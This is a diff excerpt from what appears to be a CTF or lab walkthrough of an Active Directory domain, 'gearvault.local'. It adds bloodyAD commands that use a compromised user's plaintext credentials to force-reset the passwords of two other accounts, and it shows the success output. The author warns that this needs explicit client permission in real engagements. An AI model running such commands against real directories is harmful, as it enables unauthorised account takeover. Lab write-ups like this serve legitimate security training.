@@ -704,7 +704,17 @@ One is in remote management which means i can WINRM and the other is in `IT-ADMI
 # Compromising `c.sanches` and `m.kelly`
 
 ```python
+❯❯❯ bloodyAD --host dc01.gearvault.local -d gearvault.local -u b.brown -p 'BrowN!!!2026' set password 'c.sanches' 'Password123!'
+[+] Password changed successfully!
 
+❯❯❯ bloodyAD --host dc01.gearvault.local -d gearvault.local -u b.brown -p 'BrowN!!!2026' set password 'm.kelly' 'Password123!'
+[+] Password changed successfully!
 ```
+
+Ill change both of their passwords
+
+> This should never be done in a real engagement without EXPLICIT CLIENT PERMISSION
+
+
 
 
